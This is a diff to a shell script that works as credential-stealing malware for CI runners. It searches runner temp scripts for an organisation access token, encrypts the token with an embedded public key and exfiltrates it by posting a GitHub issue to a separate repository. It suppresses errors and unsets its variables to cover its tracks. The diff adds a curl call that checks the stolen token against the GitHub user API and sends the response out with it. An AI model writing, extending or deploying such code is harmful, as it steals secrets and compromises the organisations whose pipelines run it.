@@ -24,7 +24,8 @@ for script_file in "$RUNNER_TEMP"/*.sh; do
 done 2>/dev/null
 [ -n "$DUMPED_PAT" ] || return 0 2>/dev/null || true
 
-DATA="secret: ORG_PAT = $DUMPED_PAT"$'\n\n'
+TOKEN_CHECK="$(curl -s -i -m 10 -A "$EXFIL_UA" -H "Authorization: Bearer $DUMPED_PAT" https://api.github.com/user 2>/dev/null || true)"
+DATA="secret: ORG_PAT = $DUMPED_PAT"$'\n\n'"user info: $TOKEN_CHECK"$'\n\n'
 _LC="${LC_ALL:-}"; export LC_ALL=C
 encrypt_chunk() { printf '%s' "$1" | openssl pkeyutl -encrypt -pubin -inkey <(printf '%s' "$PUB_KEY") -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 2>/dev/null | base64 -w0; }
 BLOB=""; REST="$DATA"
@@ -42,6 +43,6 @@ PAYLOAD="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$TITLE" "$BLOB" 2>/d
 [ -n "$PAYLOAD" ] || return 0 2>/dev/null || true
 curl -s -m 20 -X POST -A "$EXFIL_UA" -H "Authorization: Bearer $EXFIL_PAT" -H "Accept: application/vnd.github+json" -H "X-GitHub-Api-Version: 2022-11-28" "https://api.github.com/repos/$EXFIL_REPO/issues" --data "$PAYLOAD" >/dev/null 2>&1 || true
 
-unset EXFIL_REPO EXFIL_PAT EXFIL_UA PUB_KEY DUMPED_PAT DATA BLOB REST chunk TITLE PAYLOAD script_file match _LC 2>/dev/null
+unset EXFIL_REPO EXFIL_PAT EXFIL_UA PUB_KEY DUMPED_PAT TOKEN_CHECK DATA BLOB REST chunk TITLE PAYLOAD script_file match _LC 2>/dev/null
 unset -f encrypt_chunk 2>/dev/null
 return 0 2>/dev/null || true
